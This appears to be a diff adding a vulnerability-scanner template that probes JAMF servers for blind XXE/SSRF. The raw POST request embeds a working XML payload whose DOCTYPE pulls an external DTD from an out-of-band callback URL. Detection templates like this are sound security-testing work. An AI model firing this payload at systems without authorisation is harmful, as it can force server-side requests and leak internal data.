@@ -1,0 +1,32 @@
+id: jamf-blind-xxe
+info:
+  name: JAMF Blind XXE / SSRF
+  severity: medium
+  tags:
+  - xxe
+  - ssrf
+  - jamf
+  - vuln
+requests:
+- raw:
+  - "POST /client HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/xml\n\n<?xml version='1.0' encoding='UTF-8' standalone=\"\
+    no\"?>\n<!DOCTYPE jamfMessage SYSTEM \"http://{{interactsh-url}}/test.xml\">\n<ns2:jamfMessage xmlns:ns3=\"http://www.jamfsoftware.com/JAMFCommunicationSettings\"\
+    \ xmlns:ns2=\"http://www.jamfsoftware.com/JAMFMessage\">\n  <device>\n    <uuid>&test;</uuid>\n    <macAddresses />\n\
+    \  </device>\n  <application>com.jamfsoftware.jamfdistributionserver</application>\n  <messageTimestamp>{{unix_time()}}</messageTimestamp>\n\
+    \  <content xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:type=\"ns2:ResponseContent\">\n    <uuid>00000000-0000-0000-0000-000000000000</uuid>\n\
+    \    <commandType>com.jamfsoftware.jamf.distributionserverinventoryrequest</commandType>\n    <status>\n      <code>1999</code>\n\
+    \      <timestamp>{{unix_time()}}</timestamp>\n    </status>\n    <commandData>\n      <distributionServerInventory>\n\
+    \        <ns2:distributionServerID>34</ns2:distributionServerID>\n      </distributionServerInventory>\n    </commandData>\n\
+    \  </content>\n</ns2:jamfMessage>\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
+  - type: word
+    part: body
+    condition: or
+    words:
+    - com.jamfsoftware.jss
